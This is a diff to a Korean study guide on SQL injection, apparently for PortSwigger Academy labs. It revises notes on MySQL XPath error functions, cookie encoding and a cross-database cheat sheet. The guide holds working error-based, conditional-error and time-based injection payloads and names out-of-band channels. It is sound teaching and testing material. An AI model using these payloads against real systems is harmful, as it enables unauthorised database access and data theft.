@@ -194,9 +194,8 @@ Oracle은 상수만 조회해도 `FROM dual`이 필요합니다. `UNION`은 기�
 Error 기반은 (1) 상세 오류에 데이터를 직접 포함시키거나, (2) 조건이 참일 때만
 오류를 내 한 비트를 얻습니다. PostgreSQL의 `CAST(text AS int)`, MSSQL의
 `CONVERT(int,text)`가 대표적입니다. MySQL/MariaDB의 `EXTRACTVALUE()`와
-`UPDATEXML()`은 XML XPath 오류에 문자열을 섞는 고전 기법이지만 **MySQL 8.0에서
-제거된 레거시 함수**이므로 최신 MySQL에서 실패하는 것이 취약점 부재의 증거는
-아닙니다.
+`UPDATEXML()`은 XML XPath 오류에 문자열을 섞는 고전 기법입니다. 두 함수는 MySQL 8.4에도 남아 있지만 DB 오류가 응답에 보이지 않으면
+쓸 수 없으므로, 실패했다고 해서 취약점이 없다는 증거는 아닙니다.
 
 ```sql
 -- PostgreSQL: 변환 오류에 문자열이 포함될 수 있다.
@@ -205,7 +204,7 @@ CAST((SELECT version()) AS int)
 -- MSSQL
 CONVERT(int,(SELECT @@version))
 
--- 구형 MySQL/MariaDB 계열
+-- MySQL/MariaDB 계열
 EXTRACTVALUE(1,CONCAT(0x7e,(SELECT VERSION())))
 UPDATEXML(1,CONCAT(0x7e,(SELECT VERSION())),1)
 ```
@@ -230,7 +229,7 @@ integer: "administrator"`처럼 변환하려던 값이 DB 오류에 포함되어
 - [ ] 상세 오류는 내부 로그에만 남기고 외부에는 일관된 오류를 반환한다.
 - [ ] 변환 오류·XPath 오류와 같은 세션의 따옴표/주석 패턴을 상관 분석한다.
 
-- 출처: [PortSwigger UNION attacks](https://portswigger.net/web-security/sql-injection/union-attacks), [PortSwigger Blind SQL injection](https://portswigger.net/web-security/sql-injection/blind), [MySQL 8.0 removed features](https://dev.mysql.com/doc/refman/8.0/en/mysql-nutshell.html#mysql-nutshell-removals)
+- 출처: [PortSwigger UNION attacks](https://portswigger.net/web-security/sql-injection/union-attacks), [PortSwigger Blind SQL injection](https://portswigger.net/web-security/sql-injection/blind), [MySQL XML Functions](https://dev.mysql.com/doc/refman/8.4/en/xml-functions.html)
 
 ---
 
@@ -284,7 +283,8 @@ xyz'||(SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||'
 xyz'||(SELECT CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||'
 ```
 
-Time 랩에서는 10초 대신 Academy 안내값을 사용하되 요청을 병렬로 보내지 않습니다.
+Time 랩에서는 Academy 안내값(10초)을 그대로 쓰고 요청을 병렬로 보내지 않습니다.
+쿠키 안의 `;`는 구분자로 해석되므로 보낼 때는 `%3B`로 인코딩합니다.
 
 ```text
 x';SELECT CASE WHEN (1=1) THEN pg_sleep(10) ELSE pg_sleep(0) END--
@@ -1192,7 +1192,7 @@ MySQL로 확인해야 합니다. 데이터 dump나 `--os-shell`까지 진행할 
 | **문자열 연결** | `CONCAT(a,b)` | `a+b` | `a||b` | `a||b` | `a||b` |
 | **버전** | `@@version`, `VERSION()` | `@@version` | `version()` | `v$version`, `v$instance` | `sqlite_version()` |
 | **sleep** | `SLEEP(n)` | `WAITFOR DELAY` | `pg_sleep(n)` | `DBMS_PIPE.RECEIVE_MESSAGE` 권한 필요 | 내장 없음, 제한적 heavy query |
-| **오류 유발/노출** | 구형 `EXTRACTVALUE`, `UPDATEXML`, 변환·산술 오류 | `CONVERT(int,text)` | `CAST(text AS int)` | `TO_CHAR(1/0)`, 변환 오류 | 타입 강제가 약해 조건·함수 오류 사용 |
+| **오류 유발/노출** | `EXTRACTVALUE`, `UPDATEXML`, 변환·산술 오류 | `CONVERT(int,text)` | `CAST(text AS int)` | `TO_CHAR(1/0)`, 변환 오류 | 타입 강제가 약해 조건·함수 오류 사용 |
 | **OOB 후보** | Windows `LOAD_FILE`/`OUTFILE` UNC | `xp_dirtree`, XE file target | `dblink`, `COPY PROGRAM` | `UTL_HTTP`, `UTL_INADDR`, XML 외부 참조 | 기본 내장 OOB 함수 없음 |
 | **스택 쿼리** | 드라이버 `multipleStatements`에 좌우 | 대체로 가능 | 드라이버/protocol에 좌우 | 일반 API에서 대체로 제한 | API가 `execute`인지 `executescript`인지에 좌우 |
 | **상수 SELECT** | `SELECT 1` | `SELECT 1` | `SELECT 1` | `SELECT 1 FROM dual` | `SELECT 1` |
